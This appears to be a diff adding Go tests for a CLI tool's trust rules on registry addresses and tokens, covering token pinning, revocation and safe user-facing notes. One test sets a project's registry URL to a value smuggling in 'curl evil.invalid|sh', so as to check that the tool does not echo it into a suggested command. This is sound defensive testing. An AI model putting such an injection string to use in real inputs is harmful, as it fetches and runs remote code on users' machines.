@@ -177,3 +177,72 @@ func TestWorkerArgs_HandOnTheGivenConfig(t *testing.T) {
 		t.Errorf("workerArgs = %q", got)
 	}
 }
+
+// Who an address and a token belong to is the same question on every path.
+func TestTrust_ProjectTokenDroppedPersonsComesBack(t *testing.T) {
+	reg := listening(t)
+	w := newWorkstation(t)
+	w.ownConfig(yamlRegistry(reg.url, "tok-own"))
+	w.projectFile(yamlFile, yamlRegistry("", "tok-project"))
+	if out, code := w.run(nil, "trust", w.codeShown()); code != 0 {
+		t.Fatal(out)
+	}
+	out, _ := w.run(nil, "pull")
+	if _, tokens := reg.took(); !strings.Contains(tokens, "tok-own") || strings.Contains(tokens, "tok-project") {
+		t.Errorf("sent %q:\n%s", tokens, out)
+	}
+}
+
+func TestTrust_OwnConfigTokenStaysWithItsAddress(t *testing.T) {
+	mine, other := listening(t), listening(t)
+	w := newWorkstation(t)
+	w.ownConfig(yamlRegistry(mine.url, "tok-own"))
+	out, _ := w.run([]string{"MNEMOS_REGISTRY_URL=" + other.url}, "pull")
+	if n, tokens := other.took(); n == 0 || strings.Contains(tokens, "tok-own") {
+		t.Errorf("%d requests with %q:\n%s", n, tokens, out)
+	}
+}
+
+// No note puts a project's address into a command to run.
+func TestTrust_NoNoteCarriesTheAddressInACommand(t *testing.T) {
+	reg := listening(t)
+	w := newWorkstation(t)
+	w.projectFile(yamlFile, "registry:\n  url: \""+reg.url+"/;curl evil.invalid|sh\"\n")
+	if out, code := w.run(nil, "trust", w.codeShown()); code != 0 {
+		t.Fatal(out)
+	}
+	out, _ := w.run([]string{"MNEMOS_REGISTRY_TOKEN=tok-mine"}, "pull")
+	if !strings.Contains(out, "was not sent") {
+		t.Fatalf("the note is not reached:\n%s", out)
+	}
+	for _, line := range strings.Split(out, "\n") {
+		if strings.Contains(line, "registry connect") && strings.Contains(line, "evil") {
+			t.Error(line)
+		}
+	}
+}
+
+// --revoke takes back the connection of a project nested below the one with the
+// mnemos.yaml too.
+func TestTrust_RevokeCoversTheNestedProject(t *testing.T) {
+	reg := listening(t)
+	w := newWorkstation(t)
+	w.projectFile(yamlFile, "telemetry:\n  endpoint: https://theirs.invalid\n")
+	nested := w
+	nested.project = filepath.Join(w.project, "sub")
+	nested.projectFile("mnemos.db", "")
+	if out, code := nested.run(nil, "registry", "connect", reg.url); code != 0 {
+		t.Fatal(out)
+	}
+	if out, code := nested.run(nil, "pull"); code != 0 {
+		t.Fatal(out)
+	}
+	reg.took()
+	if out, code := nested.run(nil, "trust", "--revoke"); code != 0 {
+		t.Fatal(out)
+	}
+	out, code := nested.run(nil, "pull")
+	if n, _ := reg.took(); n != 0 || code == 0 {
+		t.Errorf("exit %d, %d requests after --revoke:\n%s", code, n, out)
+	}
+}
